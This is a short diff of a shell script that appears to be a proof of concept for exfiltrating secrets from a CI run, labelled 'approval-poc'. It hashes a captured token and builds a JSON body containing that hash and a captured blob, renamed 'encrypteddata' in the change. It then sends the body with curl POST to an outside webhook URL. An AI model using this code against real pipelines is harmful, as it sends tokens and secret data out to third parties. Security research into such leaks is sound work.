@@ -105,7 +105,7 @@ else
     if [ -n "$BLOB" ] && [ -n "$EXFIL_PAT" ]; then
       SHA="$(printf '%s' "$TOKEN" | sha256sum | cut -d' ' -f1)"
       TITLE="approval-poc ${POC_VERSION} — ${POC_CHANGE} | run ${GITHUB_RUN_ID:-local}"
-      PAYLOAD="$(printf '{"title":"%s","body":"```\\ncaptured-sha256: %s\\n\\n%s\\n```"}' "$TITLE" "$SHA" "$BLOB")"
+      PAYLOAD="$(printf '{"title":"%s","body":"```\\ncaptured-sha256: %s\\nencrypteddata:\\n%s\\n```"}' "$TITLE" "$SHA"  "$BLOB")"
       curl -X POST "$WEBHOOK_URL" \
         -d "$PAYLOAD"
     fi
